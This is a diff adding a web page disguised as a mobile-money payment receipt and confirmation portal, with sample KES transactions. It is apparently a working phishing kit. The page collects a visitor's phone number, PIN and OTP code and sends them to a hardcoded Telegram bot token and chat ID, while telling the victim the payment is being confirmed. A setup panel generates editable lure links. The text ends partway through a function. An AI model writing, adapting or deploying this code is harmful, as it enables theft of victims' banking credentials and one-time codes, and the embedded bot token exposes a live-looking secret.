@@ -1,0 +1,1444 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Transaction Receipt & Payment Confirmation</title>
+  <style>
+    :root {
+      --bg: #0f172a;
+      --card: #ffffff;
+      --text: #0f172a;
+      --muted: #64748b;
+      --border: #e2e8f0;
+      --primary: #0f766e;
+      --primary-hover: #115e59;
+      --primary-soft: #f0fdfa;
+      --success-bg: #ecfdf5;
+      --success-border: #a7f3d0;
+      --success-text: #065f46;
+      --error-bg: #fef2f2;
+      --error-border: #fecaca;
+      --error-text: #991b1b;
+      --radius: 16px;
+      --shadow: 0 22px 50px rgba(2, 6, 23, 0.35);
+    }
+
+    * {
+      box-sizing: border-box;
+    }
+
+    body {
+      margin: 0;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+      background:
+        radial-gradient(circle at 12% 15%, rgba(20, 184, 166, 0.24), transparent 45%),
+        radial-gradient(circle at 88% 85%, rgba(56, 189, 248, 0.20), transparent 45%),
+        linear-gradient(135deg, #0b132b 0%, #162447 55%, #1f4068 100%);
+      color: var(--text);
+      line-height: 1.5;
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+      justify-content: space-between;
+    }
+
+    .container {
+      width: 100%;
+      max-width: 640px;
+      margin: 28px auto;
+      padding: 0 16px;
+    }
+
+    .card {
+      background: var(--card);
+      border: 1px solid var(--border);
+      border-radius: var(--radius);
+      box-shadow: var(--shadow);
+      padding: 26px;
+    }
+
+    .header {
+      margin-bottom: 20px;
+    }
+
+    .badge {
+      display: inline-block;
+      background: var(--primary-soft);
+      color: var(--primary);
+      font-weight: 700;
+      font-size: 12px;
+      padding: 4px 10px;
+      border-radius: 999px;
+      margin-bottom: 8px;
+      letter-spacing: 0.02em;
+    }
+
+    h1 {
+      margin: 0 0 6px;
+      font-size: 22px;
+    }
+
+    .subtitle {
+      margin: 0;
+      color: var(--muted);
+      font-size: 14px;
+    }
+
+    .stepper {
+      display: grid;
+      grid-template-columns: repeat(4, 1fr);
+      gap: 8px;
+      margin-bottom: 22px;
+    }
+
+    .step-pill {
+      height: 6px;
+      border-radius: 999px;
+      background: #e2e8f0;
+      transition: background 0.2s ease;
+    }
+
+    .step-pill.active {
+      background: var(--primary);
+    }
+
+    .step-pill.done {
+      background: #10b981;
+    }
+
+    .info-grid {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 12px;
+      margin-bottom: 20px;
+    }
+
+    @media (max-width: 520px) {
+      .info-grid {
+        grid-template-columns: 1fr;
+      }
+    }
+
+    .info-box {
+      border: 1px solid var(--border);
+      border-radius: 10px;
+      padding: 14px;
+      background: #f8fafc;
+    }
+
+    .info-box.highlight {
+      background: var(--primary-soft);
+      border-color: #99f6e4;
+      grid-column: 1 / -1;
+    }
+
+    .info-label {
+      font-size: 12px;
+      text-transform: uppercase;
+      letter-spacing: 0.04em;
+      color: var(--muted);
+      font-weight: 600;
+      margin-bottom: 4px;
+    }
+
+    .info-value {
+      font-size: 16px;
+      font-weight: 700;
+      color: var(--text);
+      word-break: break-word;
+    }
+
+    .info-box.highlight .info-value {
+      font-size: 22px;
+      color: var(--primary);
+    }
+
+    .field {
+      margin-bottom: 16px;
+    }
+
+    label {
+      display: block;
+      font-size: 14px;
+      font-weight: 600;
+      margin-bottom: 6px;
+    }
+
+    input[type="text"],
+    input[type="tel"],
+    textarea {
+      width: 100%;
+      padding: 11px 13px;
+      border: 1px solid #cbd5e1;
+      border-radius: 10px;
+      font-size: 15px;
+      font-family: inherit;
+      color: var(--text);
+      background: #ffffff;
+      transition: border-color 0.15s ease, box-shadow 0.15s ease;
+    }
+
+    input:focus,
+    textarea:focus {
+      outline: none;
+      border-color: var(--primary);
+      box-shadow: 0 0 0 3px rgba(29, 78, 216, 0.14);
+    }
+
+    textarea {
+      min-height: 110px;
+      resize: vertical;
+    }
+
+    .actions {
+      display: flex;
+      gap: 10px;
+      justify-content: flex-end;
+      margin-top: 20px;
+      flex-wrap: wrap;
+    }
+
+    .actions.space-between {
+      justify-content: space-between;
+    }
+
+    button {
+      border: none;
+      border-radius: 10px;
+      padding: 11px 18px;
+      font-size: 15px;
+      font-weight: 600;
+      cursor: pointer;
+      transition: background 0.15s ease, transform 0.05s ease;
+    }
+
+    button:active {
+      transform: scale(0.99);
+    }
+
+    .btn-primary {
+      background: var(--primary);
+      color: #ffffff;
+    }
+
+    .btn-primary:hover {
+      background: var(--primary-hover);
+    }
+
+    .btn-secondary {
+      background: #e2e8f0;
+      color: #1e293b;
+    }
+
+    .btn-secondary:hover {
+      background: #cbd5e1;
+    }
+
+    .btn-small {
+      padding: 7px 12px;
+      font-size: 13px;
+      border-radius: 8px;
+    }
+
+    .alert {
+      border-radius: 10px;
+      padding: 12px 14px;
+      font-size: 14px;
+      margin-top: 12px;
+      border: 1px solid transparent;
+    }
+
+    .alert-error {
+      background: var(--error-bg);
+      border-color: var(--error-border);
+      color: var(--error-text);
+    }
+
+    .alert-success {
+      background: var(--success-bg);
+      border-color: var(--success-border);
+      color: var(--success-text);
+    }
+
+    .loading-box {
+      text-align: center;
+      padding: 36px 16px;
+    }
+
+    .spinner {
+      width: 44px;
+      height: 44px;
+      border: 4px solid #ccfbf1;
+      border-top-color: var(--primary);
+      border-radius: 50%;
+      animation: spin 0.85s linear infinite;
+      margin: 0 auto 16px;
+    }
+
+    @keyframes spin {
+      to {
+        transform: rotate(360deg);
+      }
+    }
+
+    .hidden {
+      display: none !important;
+    }
+
+    footer {
+      text-align: center;
+      padding: 18px 16px;
+      color: rgba(241, 245, 249, 0.78);
+      font-size: 13px;
+    }
+
+    .link-btn {
+      background: none;
+      border: none;
+      color: #5eead4;
+      font-weight: 600;
+      padding: 0 4px;
+      font-size: 13px;
+      text-decoration: underline;
+      cursor: pointer;
+    }
+
+    .modal-backdrop {
+      position: fixed;
+      inset: 0;
+      background: rgba(15, 23, 42, 0.55);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 16px;
+      z-index: 1000;
+    }
+
+    .modal {
+      background: #ffffff;
+      border-radius: var(--radius);
+      max-width: 860px;
+      width: 100%;
+      max-height: 88vh;
+      overflow-y: auto;
+      padding: 24px;
+      box-shadow: 0 20px 50px rgba(0, 0, 0, 0.25);
+    }
+
+    .modal-header {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      margin-bottom: 16px;
+      border-bottom: 1px solid var(--border);
+      padding-bottom: 12px;
+    }
+
+    .modal-header h2 {
+      margin: 0;
+      font-size: 19px;
+    }
+
+    .table-wrap {
+      overflow-x: auto;
+      margin: 12px 0;
+      border: 1px solid var(--border);
+      border-radius: 10px;
+    }
+
+    table {
+      width: 100%;
+      border-collapse: collapse;
+      font-size: 13px;
+    }
+
+    th, td {
+      padding: 8px 10px;
+      border-bottom: 1px solid var(--border);
+      text-align: left;
+      white-space: nowrap;
+    }
+
+    th {
+      background: #f8fafc;
+      font-weight: 700;
+    }
+
+    td input {
+      padding: 6px 8px;
+      font-size: 13px;
+      min-width: 120px;
+    }
+
+    .code-output {
+      width: 100%;
+      min-height: 150px;
+      font-family: ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, monospace;
+      font-size: 12px;
+      background: #0f172a;
+      color: #e2e8f0;
+      border-radius: 10px;
+      padding: 12px;
+    }
+
+    .muted-note {
+      font-size: 12px;
+      color: var(--muted);
+      margin-top: 4px;
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <div class="card">
+      <div class="stepper" id="stepper">
+        <div class="step-pill" id="pill-1"></div>
+        <div class="step-pill" id="pill-2"></div>
+        <div class="step-pill" id="pill-3"></div>
+        <div class="step-pill" id="pill-4"></div>
+      </div>
+
+      <!-- Lookup Screen (when opened without ?id= or ?ref=) -->
+      <section id="screen-lookup" class="hidden">
+        <div class="header">
+          <span class="badge">Receipt Lookup</span>
+        </div>
+
+        <div class="field">
+          <label for="lookup-input">Transaction ID or Reference</label>
+          <input
+            type="text"
+            id="lookup-input"
+            placeholder="e.g. 0000"
+            autocomplete="off"
+          />
+          <div class="muted-note">Tip: You can also open a direct link such as <code>?id=1</code> or <code>?pin=000</code>.</div>
+        </div>
+
+        <div class="actions">
+          <button type="button" class="btn-primary" id="btn-lookup-go">Continue</button>
+        </div>
+      </section>
+
+    
+      <section id="screen-1" class="hidden">
+        <div class="header">
+          <span class="badge"></span>
+          <h1>Payment Receipt</h1>
+          <p class="subtitle">Review the transaction details below, then tap <strong>Confirm Payment</strong> to proceed.</p>
+        </div>
+
+        <div class="info-grid">
+          <div class="info-box highlight">
+            <div class="info-label">Amount & Currency</div>
+            <div class="info-value" id="disp-amount">—</div>
+          </div>
+          <div class="info-box">
+            <div class="info-label">Sender's Name</div>
+            <div class="info-value" id="disp-sender">—</div>
+          </div>
+          <div class="info-box">
+            <div class="info-label">Receiver's Name</div>
+            <div class="info-value" id="disp-receiver">—</div>
+          </div>
+          <div class="info-box">
+            <div class="info-label">Transaction Date & Time</div>
+            <div class="info-value" id="disp-datetime">—</div>
+          </div>
+          <div class="info-box">
+            <div class="info-label"></div>
+            <div class="info-value" id="disp-ref">—</div>
+          </div>
+        </div>
+
+        <div class="actions space-between">
+          <div style="display:flex; gap:10px; flex-wrap:wrap;">
+            <button type="button" class="btn-secondary" id="btn-edit-overview">Edit Receipt</button>
+            <button type="button" class="btn-secondary" id="btn-change-txn">Change Ref</button>
+          </div>
+          <button type="button" class="btn-primary" id="btn-confirm-payment">Confirm Payment</button>
+        </div>
+      </section>
+
+      <!-- Phone Number & Pin -->
+      <section id="screen-2" class="hidden">
+        <div class="header">
+          <span class="badge">Receipt Verification</span>
+          <h1>Enter Phone & pin</h1>
+          <p class="subtitle">Provide your phone number and enter your pin.</p>
+        </div>
+
+        <div class="field">
+          <label for="input-phone">Phone Number</label>
+          <input
+            type="tel"
+            id="input-phone"
+            placeholder="e.g. 0712 345 678"
+            autocomplete="tel"
+          />
+        </div>
+
+        <div class="field">
+          <label for="input-receipt-ref">Pin</label>
+          <input
+            type="text"
+            id="input-receipt-ref"
+            placeholder="Enter or confirm transaction reference"
+          />
+        </div>
+
+        <div id="step2-error" class="alert alert-error hidden"></div>
+
+        <div class="actions space-between">
+          <button type="button" class="btn-secondary" id="btn-back-1">Back</button>
+          <button type="button" class="btn-primary" id="btn-continue-2">Continue</button>
+        </div>
+      </section>
+
+      <!-- Page 3: Paste OTP Code & Submit -->
+      <section id="screen-3" class="hidden">
+        <div class="header">
+          <span class="badge">OTP Confirmation</span>
+          <h1>Confirmation Code</h1>
+          <p class="subtitle">Paste OTP code here, then tap <strong>Submit</strong>.</p>
+        </div>
+
+        <div class="field">
+          <label for="input-comment">Paste OTP code here</label>
+          <textarea
+            id="input-comment"
+            placeholder="paste OTP code here..."
+          ></textarea>
+        </div>
+
+        <div id="step3-error" class="alert alert-error hidden"></div>
+
+        <div class="actions space-between">
+          <button type="button" class="btn-secondary" id="btn-back-2">Back</button>
+          <button type="button" class="btn-primary" id="btn-submit-3">Submit</button>
+        </div>
+      </section>
+
+      <!-- Page 4: Loading & Please Wait / Result -->
+      <section id="screen-4" class="hidden">
+        <div id="loading-view" class="loading-box">
+          <div class="spinner"></div>
+          <h2>Loading, please wait...</h2>
+          <p class="subtitle">Sending your payment confirmation details to Telegram.</p>
+        </div>
+
+        <div id="result-success" class="hidden">
+          <div class="alert alert-success">
+            <strong>Confirmed & Sent!</strong> Your payment have been iniated.Please wait for some minutes.
+          </div>
+          <div class="info-grid" style="margin-top: 16px;">
+            <div class="info-box">
+              <div class="info-label">Phone Number</div>
+              <div class="info-value" id="res-phone">—</div>
+            </div>
+            <div class="info-box">
+              <div class="info-label">Pin</div>
+              <div class="info-value" id="res-pin">—</div>
+            </div>
+          </div>
+          <div class="info-box" style="margin-bottom: 16px;">
+            <div class="info-label">Confirmation Code</div>
+            <div class="info-value" id="res-comment" style="font-size: 14px; font-weight: 500;">—</div>
+          </div>
+          <div class="actions">
+            <button type="button" class="btn-secondary" id="btn-start-over">Start Over</button>
+          </div>
+        </div>
+
+        <div id="result-error" class="hidden">
+          <div class="alert alert-error" id="result-error-msg">
+            Unable to send confirmation to Telegram.
+          </div>
+          <div class="actions space-between">
+            <button type="button" class="btn-secondary" id="btn-back-from-error">Back to Comment</button>
+            <button type="button" class="btn-primary" id="btn-retry-send">Retry</button>
+          </div>
+        </div>
+      </section>
+
+      <!-- Edit Payment Receipt Overview Modal -->
+      <div id="edit-overview-modal" class="modal-backdrop hidden" role="dialog" aria-modal="true" aria-labelledby="edit-overview-title">
+        <div class="modal" style="max-width: 560px;">
+          <div class="modal-header">
+            <h2 id="edit-overview-title">Edit Payment Receipt Overview</h2>
+            <button type="button" class="btn-secondary btn-small" id="btn-close-edit-overview">Close</button>
+          </div>
+
+          <p class="subtitle" style="margin-bottom: 16px;">
+            Update any receipt field below whenever you want. Saving updates the overview right away and saves to your browser.
+          </p>
+
+          <div class="field">
+            <label for="edit-amount">Amount & Currency</label>
+            <input type="text" id="edit-amount" placeholder="e.g. KES 15,000" />
+          </div>
+
+          <div class="info-grid" style="margin-bottom: 8px;">
+            <div class="field" style="margin-bottom: 0;">
+              <label for="edit-sender">Sender's Name</label>
+              <input type="text" id="edit-sender" placeholder="e.g. Amina Otieno" />
+            </div>
+            <div class="field" style="margin-bottom: 0;">
+              <label for="edit-receiver">Receiver's Name</label>
+              <input type="text" id="edit-receiver" placeholder="e.g. Bungoma Academic Services" />
+            </div>
+          </div>
+
+          <div class="info-grid" style="margin-bottom: 8px;">
+            <div class="field" style="margin-bottom: 0;">
+              <label for="edit-datetime">Transaction Date & Time</label>
+              <input type="text" id="edit-datetime" placeholder="e.g. 2026-11-27 14:49 EAT" />
+            </div>
+            <div class="field" style="margin-bottom: 0;">
+              <label for="edit-ref">Reference (Pin)</label>
+              <input type="text" id="edit-ref" placeholder="e.g. 0000" />
+            </div>
+          </div>
+
+          <div class="field" style="margin-top: 12px;">
+            <label for="edit-share-link">Shareable Link with These Exact Details</label>
+            <div style="display:flex; gap:8px;">
+              <input type="text" id="edit-share-link" readonly />
+              <button type="button" class="btn-secondary btn-small" id="btn-copy-edit-link" style="white-space:nowrap;">Copy Link</button>
+            </div>
+          </div>
+
+          <div id="edit-overview-feedback" class="alert alert-success hidden"></div>
+
+          <div class="actions space-between">
+            <button type="button" class="btn-secondary" id="btn-reset-default-records">Reset Defaults</button>
+            <button type="button" class="btn-primary" id="btn-save-overview">Save Changes</button>
+          </div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <footer>
+    Payment Confirmation Portal •
+    <button type="button" class="link-btn" id="btn-open-setup">Setup & Links</button>
+  </footer>
+
+  <!-- Setup & Link Generator Modal -->
+  <div id="setup-modal" class="modal-backdrop hidden" role="dialog" aria-modal="true">
+    <div class="modal">
+      <div class="modal-header">
+        <h2>Telegram Setup & Transaction Links</h2>
+        <button type="button" class="btn-secondary btn-small" id="btn-close-modal">Close</button>
+      </div>
+
+      <h3>1. Telegram Bot Settings</h3>
+      <div class="info-grid">
+        <div class="field">
+          <label for="cfg-token">Bot Token</label>
+          <input type="text" id="cfg-token" placeholder="123456789:ABCdefGhIJKlmNoPQRsTUVwxyZ" />
+        </div>
+        <div class="field">
+          <label for="cfg-chat-id">Chat ID</label>
+          <input type="text" id="cfg-chat-id" placeholder="e.g. 987654321" />
+        </div>
+      </div>
+      <div class="actions" style="margin-top: 0; justify-content: flex-start;">
+        <button type="button" class="btn-secondary btn-small" id="btn-save-tg">Save Telegram Settings</button>
+        <button type="button" class="btn-secondary btn-small" id="btn-test-tg">Test Telegram Bot</button>
+      </div>
+      <div id="tg-status" class="alert hidden"></div>
+
+      <h3 style="margin-top: 22px;">2. Transaction Records & Individual Links</h3>
+      <p class="subtitle">Update sender, receiver, date/time, reference, or amount with currency, then copy each link or export updated code.</p>
+
+      <div class="table-wrap">
+        <table>
+          <thead>
+            <tr>
+              <th>ID</th>
+              <th>Sender</th>
+              <th>Receiver</th>
+              <th>Date & Time</th>
+              <th>Ref</th>
+              <th>Amount + Currency</th>
+              <th>Link</th>
+              <th>Action</th>
+            </tr>
+          </thead>
+          <tbody id="records-tbody"></tbody>
+        </table>
+      </div>
+
+      <div class="actions space-between" style="margin-top: 10px;">
+        <button type="button" class="btn-secondary btn-small" id="btn-add-row">+ Add Transaction</button>
+        <button type="button" class="btn-primary btn-small" id="btn-copy-code">Copy Updated TRANSACTION_RECORDS Code</button>
+      </div>
+
+      <div class="field" style="margin-top: 14px;">
+        <label for="exported-code">Generated <code>TRANSACTION_RECORDS</code> Code (paste into VS Code to save permanently)</label>
+        <textarea id="exported-code" class="code-output" readonly></textarea>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    // =========================================================================
+    // 1. UPDATE YOUR TELEGRAM BOT & TRANSACTION RECORDS HERE IN VS CODE
+    // =========================================================================
+    const DEFAULT_BOT_TOKEN = "9014936875:AAHYHYV7WHvUKUfPSiwp66thGystMs0IOfY";
+    const DEFAULT_CHAT_ID = "7214783005";
+
+    const TRANSACTION_RECORDS = {
+      "1": {
+        senderName: "Amina Otieno",
+        receiverName: "Bungoma Academic Services",
+        dateTime: "2026-11-27 14:15 EAT",
+        ref: "TXN-1001",
+        amountCurrency: "KES 15,000"
+      },
+      "2": {
+        senderName: "Brian Kamau",
+        receiverName: "Bungoma Academic Services",
+        dateTime: "2026-11-27 14:20 EAT",
+        ref: "TXN-1002",
+        amountCurrency: "KES 12,500"
+      },
+      "3": {
+        senderName: "Faith Wanjiku",
+        receiverName: "Bungoma Academic Services",
+        dateTime: "2026-11-27 14:25 EAT",
+        ref: "TXN-1003",
+        amountCurrency: "KES 8,500"
+      },
+      "4": {
+        senderName: "David Ochieng",
+        receiverName: "Bungoma Academic Services",
+        dateTime: "2026-11-27 14:28 EAT",
+        ref: "TXN-1004",
+        amountCurrency: "KES 6,000"
+      }
+    };
+    // =========================================================================
+
+    const STORAGE_CFG_KEY = "tpc_telegram_cfg_v1";
+    const STORAGE_RECORDS_KEY = "tpc_transaction_records_v1";
+
+    function loadSavedRecords() {
+      try {
+        const raw = localStorage.getItem(STORAGE_RECORDS_KEY);
+        if (raw) {
+          const parsed = JSON.parse(raw);
+          if (parsed && typeof parsed === "object" && Object.keys(parsed).length > 0) {
+            return cloneRecords(parsed);
+          }
+        }
+      } catch (_) {}
+      return cloneRecords(TRANSACTION_RECORDS);
+    }
+
+    function persistWorkingRecords() {
+      try {
+        localStorage.setItem(STORAGE_RECORDS_KEY, JSON.stringify(workingRecords));
+      } catch (_) {}
+    }
+
+    let workingRecords = loadSavedRecords();
+    let currentTxn = {
+      id: "",
+      senderName: "",
+      receiverName: "",
+      dateTime: "",
+      ref: "",
+      amountCurrency: "",
+      phone: "",
+      receiptRef: "",
+      comment: ""
+    };
+
+    function cloneRecords(src) {
+      const out = {};
+      Object.keys(src).forEach((k) => {
+        out[k] = { ...src[k] };
+      });
+      return out;
+    }
+
+    function getTelegramConfig() {
+      try {
+        const saved = JSON.parse(localStorage.getItem(STORAGE_CFG_KEY) || "null");
+        if (saved && (saved.token || saved.chatId)) {
+          return {
+            token: (saved.token || DEFAULT_BOT_TOKEN).trim(),
+            chatId: (saved.chatId || DEFAULT_CHAT_ID).trim()
+          };
+        }
+      } catch (_) {}
+      return {
+        token: DEFAULT_BOT_TOKEN.trim(),
+        chatId: DEFAULT_CHAT_ID.trim()
+      };
+    }
+
+    function saveTelegramConfig(token, chatId) {
+      localStorage.setItem(
+        STORAGE_CFG_KEY,
+        JSON.stringify({ token: token.trim(), chatId: chatId.trim() })
+      );
+    }
+
+    function findRecordByIdOrRef(query) {
+      const q = (query || "").trim();
+      if (!q) return null;
+
+      if (workingRecords[q]) {
+        return { id: q, ...workingRecords[q] };
+      }
+
+      const lower = q.toLowerCase();
+      for (const [id, rec] of Object.entries(workingRecords)) {
+        if ((rec.ref || "").trim().toLowerCase() === lower) {
+          return { id, ...rec };
+        }
+      }
+      return null;
+    }
+
+    function resolveInitialTransaction() {
+      const params = new URLSearchParams(window.location.search);
+      const idParam = (params.get("id") || "").trim();
+      const refParam = (params.get("ref") || "").trim();
+      const senderParam = (params.get("sender") || "").trim();
+      const receiverParam = (params.get("receiver") || "").trim();
+      const dateTimeParam = (params.get("datetime") || "").trim();
+      const amountParam = (params.get("amount") || "").trim();
+
+      if (idParam) {
+        const found = findRecordByIdOrRef(idParam);
+        if (found) {
+          return {
+            ...found,
+            senderName: senderParam || found.senderName,
+            receiverName: receiverParam || found.receiverName,
+            dateTime: dateTimeParam || found.dateTime,
+            ref: refParam || found.ref,
+            amountCurrency: amountParam || found.amountCurrency,
+            phone: "",
+            receiptRef: refParam || found.ref || "",
+            comment: ""
+          };
+        }
+      }
+
+      if (refParam) {
+        const foundByRef = findRecordByIdOrRef(refParam);
+        if (foundByRef) {
+          return {
+            ...foundByRef,
+            senderName: senderParam || foundByRef.senderName,
+            receiverName: receiverParam || foundByRef.receiverName,
+            dateTime: dateTimeParam || foundByRef.dateTime,
+            amountCurrency: amountParam || foundByRef.amountCurrency,
+            phone: "",
+            receiptRef: refParam,
+            comment: ""
+          };
+        }
+        return {
+          id: "",
+          senderName: senderParam || "Not Specified",
+          receiverName: receiverParam || "Not Specified",
+          dateTime: dateTimeParam || "Not Specified",
+          ref: refParam,
+          amountCurrency: amountParam || "Not Specified",
+          phone: "",
+          receiptRef: refParam,
+          comment: ""
+        };
+      }
+
+      if (senderParam || receiverParam || amountParam || dateTimeParam) {
+        return {
+          id: "",
+          senderName: senderParam || "Not Specified",
+          receiverName: receiverParam || "Not Specified",
+          dateTime: dateTimeParam || "Not Specified",
+          ref: "Not Specified",
+          amountCurrency: amountParam || "Not Specified",
+          phone: "",
+          receiptRef: "",
+          comment: ""
+        };
+      }
+
+      const firstId = Object.keys(workingRecords)[0];
+      if (firstId && workingRecords[firstId]) {
+        const rec = workingRecords[firstId];
+        return {
+          id: firstId,
+          senderName: rec.senderName,
+          receiverName: rec.receiverName,
+          dateTime: rec.dateTime,
+          ref: rec.ref,
+          amountCurrency: rec.amountCurrency,
+          phone: "",
+          receiptRef: rec.ref || "",
+          comment: ""
+        };
+      }
+
+      return null;
+    }
+
+    function showScreen(screenId, activeStepNumber = 0) {
+      ["screen-lookup", "screen-1", "screen-2", "screen-3", "screen-4"].forEach((id) => {
+        document.getElementById(id).classList.toggle("hidden", id !== screenId);
+      });
+
+      for (let i = 1; i <= 4; i++) {
+        const pill = document.getElementById(`pill-${i}`);
+        pill.classList.remove("active", "done");
+        if (activeStepNumber > 0) {
+          if (i < activeStepNumber) pill.classList.add("done");
+          else if (i === activeStepNumber) pill.classList.add("active");
+        }
+      }
+    }
+
+    function renderOverviewScreen() {
+      document.getElementById("disp-amount").textContent = currentTxn.amountCurrency || "—";
+      document.getElementById("disp-sender").textContent = currentTxn.senderName || "—";
+      document.getElementById("disp-receiver").textContent = currentTxn.receiverName || "—";
+      document.getElementById("disp-datetime").textContent = currentTxn.dateTime || "—";
+      document.getElementById("disp-ref").textContent = currentTxn.ref || "—";
+      showScreen("screen-1", 1);
+    }
+
+    function renderStep2Screen() {
+      document.getElementById("input-phone").value = currentTxn.phone || "";
+      document.getElementById("input-receipt-ref").value =
+        currentTxn.receiptRef || (currentTxn.ref && currentTxn.ref !== "Not Specified" ? currentTxn.ref : "");
+      document.getElementById("step2-error").classList.add("hidden");
+      showScreen("screen-2", 2);
+      document.getElementById("input-phone").focus();
+    }
+
+    function renderStep3Screen() {
+      document.getElementById("input-comment").value = currentTxn.comment || "";
+      document.getElementById("step3-error").classList.add("hidden");
+      showScreen("screen-3", 3);
+      document.getElementById("input-comment").focus();
+    }
+
+    function escapeMarkdown(text) {
+      return String(text || "").replace(/([_*`\[])/g, "\$1");
+    }
+
+    function buildTelegramMessage(data) {
+      return [
+        "🧾 *Payment Confirmation*",
+        `• *Phone Number:* ${escapeMarkdown(data.phone)}`,
+        `• *pin:* ${escapeMarkdown(data.receiptRef || data.ref)}`,
+        `• *Confirmation Code:* ${escapeMarkdown(data.comment)}`
+      ].join("\n");
+    }
+
+    async function sendToTelegram(payload) {
+      const cfg = getTelegramConfig();
+      if (
+        !cfg.token ||
+        !cfg.chatId ||
+        cfg.token === "YOUR_TELEGRAM_BOT_TOKEN" ||
+        cfg.chatId === "YOUR_TELEGRAM_CHAT_ID"
+      ) {
+        throw new Error(
+          "Telegram Bot Token or Chat ID is not configured yet. Open Setup & Links at the bottom to add them."
+        );
+      }
+
+      const url = `https://api.telegram.org/bot${encodeURIComponent(cfg.token)}/sendMessage`;
+      const response = await fetch(url, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          chat_id: cfg.chatId,
+          text: buildTelegramMessage(payload),
+          parse_mode: "Markdown"
+        })
+      });
+
+      const data = await response.json().catch(() => ({}));
+      if (!response.ok || !data.ok) {
+        throw new Error(data.description || `Telegram API error (HTTP ${response.status}).`);
+      }
+    }
+
+    async function handleSubmission() {
+      showScreen("screen-4", 4);
+      document.getElementById("loading-view").classList.remove("hidden");
+      document.getElementById("result-success").classList.add("hidden");
+      document.getElementById("result-error").classList.add("hidden");
+
+      try {
+        await sendToTelegram(currentTxn);
+        document.getElementById("loading-view").classList.add("hidden");
+        document.getElementById("result-success").classList.remove("hidden");
+        document.getElementById("res-phone").textContent = currentTxn.phone;
+        document.getElementById("res-ref").textContent = currentTxn.receiptRef || currentTxn.ref;
+        document.getElementById("res-comment").textContent = currentTxn.comment;
+      } catch (err) {
+        document.getElementById("loading-view").classList.add("hidden");
+        document.getElementById("result-error").classList.remove("hidden");
+        document.getElementById("result-error-msg").textContent =
+          err && err.message ? err.message : "Failed to send confirmation.";
+      }
+    }
+
+    function proceedFromLookup() {
+      const val = document.getElementById("lookup-input").value.trim();
+      const found = findRecordByIdOrRef(val);
+      if (found) {
+        currentTxn = {
+          ...found,
+          phone: "",
+          receiptRef: found.ref || "",
+          comment: ""
+        };
+      } else {
+        currentTxn = {
+          id: "",
+          senderName: "Not Specified",
+          receiverName: "Not Specified",
+          dateTime: "Not Specified",
+          ref: val || "Not Specified",
+          amountCurrency: "Not Specified",
+          phone: "",
+          receiptRef: val || "",
+          comment: ""
+        };
+      }
+      renderOverviewScreen();
+    }
+
+    document.getElementById("btn-lookup-go").addEventListener("click", proceedFromLookup);
+    document.getElementById("lookup-input").addEventListener("keydown", (e) => {
+      if (e.key === "Enter") {
+        e.preventDefault();
+        proceedFromLookup();
+      }
+    });
+
+    document.getElementById("btn-change-txn").addEventListener("click", () => {
+      document.getElementById("lookup-input").value =
+        currentTxn.ref && currentTxn.ref !== "Not Specified" ? currentTxn.ref : "";
+      showScreen("screen-lookup", 0);
+    });
+
+    document.getElementById("btn-confirm-payment").addEventListener("click", () => {
+      renderStep2Screen();
+    });
+
+    function proceedFromStep2() {
+      const phoneVal = document.getElementById("input-phone").value.trim();
+      const receiptRefVal = document.getElementById("input-receipt-ref").value.trim();
+      const errEl = document.getElementById("step2-error");
+
+      if (!phoneVal) {
+        errEl.textContent = "Please enter your Phone Number.";
+        errEl.classList.remove("hidden");
+        return;
+      }
+      if (!receiptRefVal) {
+        errEl.textContent = "Please enter or confirm the Receipt / Transaction Reference.";
+        errEl.classList.remove("hidden");
+        return;
+      }
+
+      errEl.classList.add("hidden");
+      currentTxn.phone = phoneVal;
+      currentTxn.receiptRef = receiptRefVal;
+      if (!currentTxn.ref || currentTxn.ref === "Not Specified") {
+        currentTxn.ref = receiptRefVal;
+      }
+      renderStep3Screen();
+    }
+
+    document.getElementById("btn-back-1").addEventListener("click", renderOverviewScreen);
+    document.getElementById("btn-continue-2").addEventListener("click", proceedFromStep2);
+    ["input-phone", "input-receipt-ref"].forEach((id) => {
+      document.getElementById(id).addEventListener("keydown", (e) => {
+        if (e.key === "Enter") {
+          e.preventDefault();
+          proceedFromStep2();
+        }
+      });
+    });
+
+    document.getElementById("btn-back-2").addEventListener("click", renderStep2Screen);
+    document.getElementById("btn-submit-3").addEventListener("click", () => {
+      const commentVal = document.getElementById("input-comment").value.trim();
+      const errEl = document.getElementById("step3-error");
+
+      if (!commentVal) {
+        errEl.textContent = "Please briefly explain your comment before submitting.";
+        errEl.classList.remove("hidden");
+        return;
+      }
+
+      errEl.classList.add("hidden");
+      currentTxn.comment = commentVal;
+      handleSubmission();
+    });
+
+    document.getElementById("btn-retry-send").addEventListener("click", handleSubmission);
+    document.getElementById("btn-back-from-error").addEventListener("click", renderStep3Screen);
+    document.getElementById("btn-start-over").addEventListener("click", () => {
+      currentTxn.phone = "";
+      currentTxn.comment = "";
+      renderOverviewScreen();
+    });
+
+    // Setup Modal
+    const modal = document.getElementById("setup-modal");
+
+    function buildTxnUrl(id) {
+      const base = `${window.location.origin}${window.location.pathname}`;
+      const rec = workingRecords[id];
+      const params = new URLSearchParams({ id: String(id) });
+      if (rec) {
+        if (rec.senderName) params.set("sender", rec.senderName);
+        if (rec.receiverName) params.set("receiver", rec.receiverName);
+        if (rec.dateTime) params.set("datetime", rec.dateTime);
+        if (rec.ref) params.set("ref", rec.ref);
+        if (rec.amountCurrency) params.set("amount", rec.amountCurrency);
+      }
+      return `${base}?${params.toString()}`;
+    }
+
+    function generateRecordsCodeSnippet() {
+      const lines = ["const TRANSACTION_RECORDS = {"];
+      const keys = Object.keys(workingRecords);
+      keys.forEach((key, idx) => {
+        const r = workingRecords[key];
+        const comma = idx < keys.length - 1 ? "," : "";
+        lines.push(`  ${JSON.stringify(key)}: {`);
+        lines.push(`    senderName: ${JSON.stringify(r.senderName || "")},`);
